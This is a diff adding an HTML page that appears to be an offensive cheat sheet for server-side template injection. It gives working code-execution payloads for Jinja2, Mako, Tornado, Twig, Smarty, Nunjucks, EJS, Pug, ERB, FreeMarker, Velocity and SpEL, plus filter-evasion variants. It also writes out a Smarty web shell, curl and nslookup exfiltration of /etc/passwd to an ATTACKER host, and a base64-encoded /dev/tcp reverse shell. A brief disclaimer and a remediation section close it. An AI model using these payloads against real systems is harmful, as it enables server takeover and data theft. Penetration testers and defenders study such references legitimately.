@@ -1,0 +1,281 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Server-side template injection — Reference</title>
+<style>
+:root{
+  --bg:#0a0e14; --panel:#0f1620; --panel2:#0c121b; --code:#070b11;
+  --border:#1c2838; --text:#c9d4df; --muted:#7f8c9b; --soft:#9fb0c0;
+  --accent:#2bd4a0; --accent-d:#1f8f5f; --amber:#e0a54a; --blue:#6cb6ff;
+  --sidebar:272px;
+}
+body.light{
+  --bg:#f5f7fa; --panel:#ffffff; --panel2:#eef1f5; --code:#f4f6f9;
+  --border:#d7dde4; --text:#1b232b; --muted:#5a6672; --soft:#36424e;
+  --accent:#0f8f5f; --accent-d:#0f8f5f; --amber:#b5771a; --blue:#1769c0;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+.chips{display:flex;flex-wrap:wrap;gap:5px;margin:0 2px 12px}
+.chip{background:var(--code);border:1px solid var(--border);color:var(--muted);border-radius:20px;
+  padding:3px 10px;font-size:11.5px;cursor:pointer;user-select:none}
+.chip:hover{color:var(--text)}
+.chip.on{background:#10251d;color:var(--accent);border-color:var(--accent-d)}
+body.light .chip.on{background:#e3f3ec}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:#10251d;color:var(--accent);border-left-color:var(--accent)}
+body.light #nav a.active{background:#e3f3ec}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.ln{display:block}
+.c-cmt{color:var(--muted)}
+.lbl-con{color:var(--accent);font-weight:700}
+.lbl-sin{color:var(--amber);font-weight:700}
+.lbl-alt{color:var(--blue);font-weight:700}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+/* filtro por motor */
+body[class*="eng-"] .ln[data-eng]{display:none}
+body.eng-mysql .ln[data-eng="mysql"],
+body.eng-postgres .ln[data-eng="postgres"],
+body.eng-mssql .ln[data-eng="mssql"],
+body.eng-oracle .ln[data-eng="oracle"],
+body.eng-sqlite .ln[data-eng="sqlite"]{display:block}
+body[class*="eng-"] .ln.blank{display:none}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#06281d;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">SS<span>TI</span></div>
+  <span class="tag">SSTI reference · by what the engine answers</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>Server-side template injection — Reference</h1>
+    <div class="sub">If your text becomes part of the template, the template engine works for you</div>
+  </div>
+  <div id="content">
+<p>A practical reference for finding and exploiting <strong>server-side template injection</strong>. It is organised by what comes back when you type an expression: a number, an error, nothing. Use only on systems you are authorized to test.</p>
+<h1 id="workflow">Workflow</h1>
+<pre><code><span class="ln">1. Find a field the site repeats back: here, on another page, in an email, in a PDF.</span><span class="ln">2. Type an expression in every syntax. Is anything evaluated?</span><span class="ln">3. Which engine? The arithmetic and the error messages tell.</span><span class="ln">4. Read what the template was given (variables, settings) before trying to run anything.</span><span class="ln">5. Run code: each engine has its own short road to a shell.</span><span class="ln">6. Refused? Filtered characters, no output, or a sandbox each have their own section.</span></code></pre>
+<h1 id="is-it-evaluated">Is it evaluated?</h1>
+<pre><code><span class="ln">{{7*7}}    ${7*7}    &lt;%= 7*7 %&gt;    #{7*7}    {7*7}    {{7*'7'}}    @(7*7)    [[${7*7}]]</span></code></pre>
+<p>One line with everything, to see which piece changes:</p>
+<pre><code><span class="ln">a{{7*7}}b${7*7}c&lt;%= 7*7 %&gt;d#{7*7}e</span></code></pre>
+<p>If the page shows <code>49</code> somewhere, that syntax is live. If it shows your text unchanged, it is data (or the output is escaped: look at the source). If it breaks, read the error.</p>
+<p>Your text may already be <strong>inside</strong> an expression (<code>{{ "Hello " + NAME }}</code>, <code>{% if NAME %}</code>). Then <code>{{7*7}}</code> is a syntax error but <code>7*7</code>, <code>"+7*7+"</code> or <code>}}{{7*7}}{{</code> work.</p>
+<h1 id="which-engine">Which engine</h1>
+<table>
+<thead><tr><th>You type</th><th>Answer</th><th>Engine</th></tr></thead>
+<tbody>
+<tr><td><code>{{7*'7'}}</code></td><td><code>7777777</code></td><td>Jinja2 (Python)</td></tr>
+<tr><td><code>{{7*'7'}}</code></td><td><code>49</code></td><td>Twig (PHP), Nunjucks (Node)</td></tr>
+<tr><td><code>{{7*7}}</code> works, <code>{{ cycler }}</code> fails, <code>{% import os %}</code> works</td><td></td><td>Tornado (Python)</td></tr>
+<tr><td><code>${7*7}</code></td><td><code>49</code></td><td>Mako (Python), FreeMarker (Java), Thymeleaf/SpEL, EL</td></tr>
+<tr><td><code>&lt;%= 7*7 %&gt;</code></td><td><code>49</code></td><td>ERB (Ruby), EJS (Node), JSP</td></tr>
+<tr><td><code>#{7*7}</code></td><td><code>49</code></td><td>Pug (Node), Ruby string interpolation, Thymeleaf</td></tr>
+<tr><td><code>{7*7}</code></td><td><code>49</code></td><td>Smarty (PHP)</td></tr>
+<tr><td><code>{{7*7}}</code> unchanged, <code>{{this}}</code> prints <code>[object Object]</code></td><td></td><td>Handlebars (Node): no arithmetic</td></tr>
+</tbody>
+</table>
+<table>
+<thead><tr><th>In the error</th><th>Engine</th></tr></thead>
+<tbody>
+<tr><td><code>jinja2.exceptions.UndefinedError</code>, <code>TemplateSyntaxError</code></td><td>Jinja2</td></tr>
+<tr><td><code>jinja2.exceptions.SecurityError</code></td><td>Jinja2 in a sandbox</td></tr>
+<tr><td><code>mako.exceptions</code></td><td>Mako</td></tr>
+<tr><td><code>&lt;string&gt;.generated.py</code>, <code>tornado.template.ParseError</code></td><td>Tornado</td></tr>
+<tr><td><code>Twig\Error\SyntaxError</code></td><td>Twig 2 and 3 (<code>Twig_Error_Syntax</code> in 1.x)</td></tr>
+<tr><td><code>Smarty\CompilerException</code>, <code>SmartyCompilerException</code></td><td>Smarty</td></tr>
+<tr><td><code>(unknown path) [Line 1, Column 3]</code>, <code>Template render error</code></td><td>Nunjucks</td></tr>
+<tr><td><code>Could not find matching close tag for "&lt;%"</code></td><td>EJS</td></tr>
+<tr><td><code>(erb):1: syntax error</code></td><td>ERB</td></tr>
+<tr><td><code>freemarker.core.ParseException</code></td><td>FreeMarker</td></tr>
+<tr><td><code>SpelEvaluationException</code>, <code>org.thymeleaf</code></td><td>Spring: SpEL, Thymeleaf</td></tr>
+</tbody>
+</table>
+<p>Break it on purpose: <code>{{</code>, <code>${</code>, <code>&lt;%=</code>, <code>{{ a.b.c }}</code>, <code>{% zzz %}</code>.</p>
+<h1 id="python">Python</h1>
+<h2 id="jinja2">Jinja2</h2>
+<p>Read first: the context often has what you came for.</p>
+<pre><code><span class="ln">{{ config }}    {{ config.items() }}    {{ self.__dict__ }}    {{ request.environ }}    {{ settings }}</span></code></pre>
+<p>Then code. Any of these reaches <code>os</code>:</p>
+<pre><code><span class="ln">{{ cycler.__init__.__globals__.os.popen('id').read() }}</span><span class="ln">{{ lipsum.__globals__['os'].popen('id').read() }}</span><span class="ln">{{ joiner.__init__.__globals__.os.popen('id').read() }}</span><span class="ln">{{ namespace.__init__.__globals__.os.popen('id').read() }}</span><span class="ln">{{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read() }}</span><span class="ln">{{ ''.__class__.__mro__[1].__subclasses__() }}                 # the long way: find Popen in the list</span></code></pre>
+<p>In Flask there are more doors: <code>{{ config.__class__.__init__.__globals__['os'].popen('id').read() }}</code>, <code>{{ request.application.__globals__.__builtins__.__import__('os').popen('id').read() }}</code>, <code>{{ url_for.__globals__.os.popen('id').read() }}</code>.</p>
+<h2 id="getting-past-filters-in-jinja2">Getting past filters in Jinja2</h2>
+<table>
+<thead><tr><th>Blocked</th><th>Use instead</th></tr></thead>
+<tbody>
+<tr><td><code>.</code></td><td>`x\</td><td>attr('name')<code>, or </code>x['name']`</td></tr>
+<tr><td><code>[</code> <code>]</code></td><td>`x\</td><td>attr('name')<code>, </code>x.get('key')<code>, </code>x.__getitem__(0)`</td></tr>
+<tr><td><code>_</code></td><td><code>'\x5f\x5fglobals\x5f\x5f'</code> inside a string, with `\</td><td>attr()`</td></tr>
+<tr><td>a word (<code>os</code>, <code>popen</code>, <code>class</code>)</td><td>split it: <code>'o'~'s'</code>, <code>'\x6fs'</code>, `'po''pen'\</td><td>join<code>, </code>'SO'\</td><td>lower`</td></tr>
+<tr><td>quotes</td><td><code>request.args.x</code> (Flask), `dict(os=1)\</td><td>list\</td><td>first<code>, </code>chr<code> built from </code>()\</td><td>string`</td></tr>
+<tr><td><code>{{</code></td><td><code>{% print(...) %}</code>, <code>{% if ... %}1{% endif %}</code></td></tr>
+<tr><td>spaces</td><td>`{{lipsum</td><td>attr('x')}}` needs none</td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln">{{ lipsum|attr('\x5f\x5fglobals\x5f\x5f')|attr('get')('\x6fs')|attr('p\x6fpen')('id')|attr('read')() }}</span><span class="ln">{{ lipsum|attr(request.args.a)|attr('get')(request.args.b)|attr(request.args.c)(request.args.d)|attr('read')() }}</span></code></pre>
+<p>The second one keeps every suspicious word in the query string (<code>?a=__globals__&amp;b=os&amp;c=popen&amp;d=id</code>), where the filter does not look. Flask only.</p>
+<h2 id="mako-and-tornado">Mako and Tornado</h2>
+<pre><code><span class="ln">Mako      ${7*7}    ${open('/etc/passwd').read()}</span><span class="ln">          &lt;% import os %&gt;${os.popen('id').read()}</span><span class="ln">          ${self.module.cache.util.os.popen('id').read()}</span><span class="ln blank">&nbsp;</span><span class="ln">Tornado   {{7*7}}   {% import os %}{{ os.popen('id').read() }}</span><span class="ln">          {{ open('/etc/passwd').read() }}</span><span class="ln">          {{ __import__('os').popen('id').read() }}</span><span class="ln blank">&nbsp;</span><span class="ln">Django    {{ settings.SECRET_KEY }}   {% debug %}   {% include 'admin/base.html' %}     data only</span></code></pre>
+<h1 id="php">PHP</h1>
+<h2 id="twig">Twig</h2>
+<pre><code><span class="ln">{{ _self }}    {{ _context|keys|join(',') }}    {{ dump() }}             what is there (dump needs debug)</span><span class="ln">{{ ['id']|map('system')|join }}                                          Twig 1.41, 2.10, 3.x</span><span class="ln">{{ ['id']|filter('system') }}</span><span class="ln">{{ ['id',0]|sort('system')|join }}</span><span class="ln">{{ {'/etc/passwd':1}|keys|map('file_get_contents')|join }}               read a file without a shell</span><span class="ln">{{ _self.env.registerUndefinedFilterCallback('exec') }}{{ _self.env.getFilter('id') }}     Twig 1.x only</span></code></pre>
+<p>Smarty: <code>{system('id')}</code> (old versions), <code>{$smarty.version}</code>, <code>{Smarty_Internal_Write_File::writeFile($SCRIPT_NAME,"&lt;?php passthru($_GET['c']); ?&gt;",self::clearConfig())}</code>. Blade and Latte: <code>{{ system('id') }}</code> and <code>{=system('id')}</code> if you can write a template at all.</p>
+<h1 id="javascript-and-ruby">JavaScript and Ruby</h1>
+<h2 id="node">Node</h2>
+<pre><code><span class="ln">Nunjucks    {{ range.constructor("return global.process.mainModule.require('child_process').execSync('id')")() }}</span><span class="ln">EJS         &lt;%= global.process.mainModule.require('child_process').execSync('id') %&gt;</span><span class="ln">Pug         #{global.process.mainModule.require('child_process').execSync('id')}</span><span class="ln">            - var x = global.process.mainModule.require('child_process').execSync('id')</span><span class="ln">Handlebars  no expressions: needs a helper that evaluates, or a known gadget chain for its version</span></code></pre>
+<p>Anything that gives you a function gives you <code>Function</code> through <code>.constructor</code>. If <code>mainModule</code> is missing (ES modules), try <code>process.binding('spawn_sync')</code> or <code>import('child_process')</code>.</p>
+<h2 id="ruby">Ruby</h2>
+<pre><code><span class="ln">ERB     &lt;%= 7*7 %&gt;    &lt;%= File.read('/etc/passwd') %&gt;    &lt;%= `id` %&gt;    &lt;%= system('id') %&gt;</span><span class="ln">        &lt;%= IO.popen('id').read %&gt;    &lt;%= Dir.entries('/') %&gt;</span><span class="ln">Slim    #{ `id` }</span><span class="ln">Liquid  data only: {{ site }}  {{ page }}  {% for x in site.users %}</span></code></pre>
+<h1 id="java-briefly">Java, briefly</h1>
+<pre><code><span class="ln">FreeMarker   ${7*7}   &lt;#assign ex="freemarker.template.utility.Execute"?new()&gt;${ex("id")}</span><span class="ln">Velocity     #set($x=7*7)$x   #set($e="e")$e.getClass().forName("java.lang.Runtime").getMethod("getRuntime",null).invoke(null,null).exec("id")</span><span class="ln">SpEL         ${7*7}   ${T(java.lang.Runtime).getRuntime().exec('id')}</span><span class="ln">Thymeleaf    __${T(java.lang.Runtime).getRuntime().exec('id')}__::.x     in a view name or fragment</span></code></pre>
+<h1 id="when-it-is-harder">When it is harder</h1>
+<h2 id="no-output">No output</h2>
+<p>The template is rendered somewhere you cannot see: an email, a PDF, a background job.</p>
+<pre><code><span class="ln">1. Does it run?  Time:    {{ cycler.__init__.__globals__.os.popen('sleep 5').read() }}</span><span class="ln">2. Out of band:           ... .popen('curl -s "http://ATTACKER/x?d=$(base64 -w0 /etc/passwd)"').read()</span><span class="ln">                          ... .popen('nslookup $(whoami).ATTACKER').read()</span><span class="ln">3. Somewhere you can read: write the output into the web root, a profile field, a log you can open.</span><span class="ln">4. One bit at a time:     ... .popen('grep -q ^root /etc/passwd &amp;&amp; sleep 3').read()</span></code></pre>
+<p>Encode what you send (<code>base64 -w0</code>): keys and files have characters that break a URL.</p>
+<h2 id="a-sandbox">A sandbox</h2>
+<p><code>SecurityError</code>, <code>is not allowed</code>, <code>access to attribute ... is unsafe</code>: the engine itself refuses. Stop hunting for the interpreter and look at what the template was <strong>given</strong>.</p>
+<pre><code><span class="ln">{{ self }}  {{ fmt }}  {{ helpers }}      print every variable the page mentions: a repr often lists methods</span><span class="ln">{{ user.__class__ }}                      which attributes are refused, and which are not</span></code></pre>
+<ul>
+<li>Helpers written by the application are ordinary code with ordinary bugs: one that reads a</li>
+</ul>
+<p>file by name (<code>include</code>, <code>partial</code>, <code>asset</code>, <code>attachment</code>) takes <code>../</code>. If <code>../</code> is removed once, <code>....//</code> survives it. An absolute path may replace the base folder altogether.</p>
+<ul>
+<li>Objects from the application carry references: <code>order.customer.account</code>, a database handle,</li>
+</ul>
+<p>a settings object, a mailer.</p>
+<ul>
+<li>Known escapes exist for old versions (Jinja2 before 2.10.1 and <code>str.format</code>, Twig sandbox</li>
+</ul>
+<p>bypasses, FreeMarker <code>?api</code>). Check the version.</p>
+<h2 id="from-the-template-to-a-shell">From the template to a shell</h2>
+<pre><code><span class="ln">bash -c 'bash -i &gt;&amp; /dev/tcp/ATTACKER/443 0&gt;&amp;1'</span></code></pre>
+<p>Quotes inside quotes inside a URL go wrong. Encode the command and decode it on the server:</p>
+<pre><code><span class="ln">echo 'bash -i &gt;&amp; /dev/tcp/ATTACKER/443 0&gt;&amp;1' | base64          # YmFzaCAtaSA+Ji...</span><span class="ln">{{ cycler.__init__.__globals__.os.popen('echo YmFzaCAtaSA+Ji... | base64 -d | bash').read() }}</span></code></pre>
+<h1 id="reporting-and-fixing">Reporting and fixing</h1>
+<ul>
+<li>Show the smallest proof: <code>{{7*7}}</code> rendering 49, then one command (<code>id</code>), then stop.</li>
+<li>The fix is never a block list. Do not build templates from user input: pass the input as a</li>
+</ul>
+<p><strong>variable</strong> to a fixed template (<code>render("Dear {{ name }}", name=input)</code>).</p>
+<ul>
+<li>If users must write templates, use a logic-less engine or a real sandbox, and review every</li>
+</ul>
+<p>helper and object handed to it as if it were an API exposed to the internet. It is.</p>
+  </div>
+</main>
+<button id="top" title="Top">↑</button>
+<script>
+const content=document.getElementById('content'), nav=document.getElementById('nav');
+const heads=[...content.querySelectorAll('h1,h2')];
+heads.forEach(h=>{const a=document.createElement('a');a.href='#'+h.id;a.textContent=h.textContent;
+  if(h.tagName==='H2')a.className='sub';a.dataset.id=h.id;nav.appendChild(a);});
+const links=[...nav.querySelectorAll('a')], byId={}; links.forEach(l=>byId[l.dataset.id]=l);
+const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){
+  links.forEach(l=>l.classList.remove('active'));const l=byId[e.target.id];
+  if(l){l.classList.add('active');l.scrollIntoView({block:'nearest'});}}}),
+  {rootMargin:'-10% 0px -80% 0px'});
+heads.forEach(h=>io.observe(h));
+
+content.querySelectorAll('pre').forEach(pre=>{
+  const w=document.createElement('div');w.className='codewrap';
+  pre.parentNode.insertBefore(w,pre);w.appendChild(pre);
+  const b=document.createElement('button');b.className='copy';b.textContent='copy';
+  b.onclick=()=>{navigator.clipboard.writeText(pre.innerText).then(()=>{
+    b.textContent='copied';b.classList.add('ok');
+    setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1200);}).catch(()=>{});};
+  w.appendChild(b);});
+
+const f=document.getElementById('filter');
+f.addEventListener('input',()=>{const q=f.value.trim().toLowerCase();
+  links.forEach(l=>l.classList.toggle('hidden', q && !l.textContent.toLowerCase().includes(q)));});
+
+const KEY='websec-reference-theme';
+try{if(localStorage.getItem(KEY)==='light')document.body.classList.add('light');}catch(_){}
+document.getElementById('theme').onclick=()=>{
+  document.body.classList.toggle('light');
+  try{localStorage.setItem(KEY, document.body.classList.contains('light')?'light':'dark');}catch(_){}
+};
+
+const topBtn=document.getElementById('top');
+addEventListener('scroll',()=>{topBtn.style.display=scrollY>500?'block':'none';});
+topBtn.onclick=()=>scrollTo({top:0,behavior:'smooth'});
+const menu=document.getElementById('menu'), sb=document.getElementById('sidebar');
+menu.onclick=()=>sb.classList.toggle('open');
+nav.addEventListener('click',e=>{if(e.target.tagName==='A')sb.classList.remove('open');});
+</script>
+</body>
+</html>
